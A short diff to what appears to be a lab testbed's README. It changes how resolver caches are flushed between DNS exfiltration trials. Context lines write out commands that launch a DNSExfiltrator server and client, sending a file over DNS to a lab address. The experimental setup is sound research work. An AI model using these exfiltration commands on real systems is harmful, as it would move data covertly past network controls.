@@ -114,7 +114,7 @@ For every configuration `main.py`:
 
 1. stops the previous client and server (`pkill`),
 2. writes the configuration's `domains` to both domain files,
-3. flushes cached answers for these domains on resolver, root and TLD server (`rndc flushtree`), so the transfer reaches this configuration's server,
+3. empties the caches of resolver, root and TLD server (`rndc flush`; with `network_model.flush_all_caches: false` only these domains, `rndc flushtree`), so the transfer reaches this configuration's server,
 4. starts the server: `python3 -u /app/dnsExfiltrator.py -f /app/domains.txt -p <password> -o /app/outputfile`,
 5. opens the window (timer, background replays) and starts the client:
    `mono /app/DNSExfiltrator.exe /data/<file> /data/domains.txt <password> s=172.16.0.2 t=<throttle> tr=<throttle_random> l=<label_max_size> e=<encoding> dil=<dilution>` (`retry` and `retrydelay` keep their defaults),
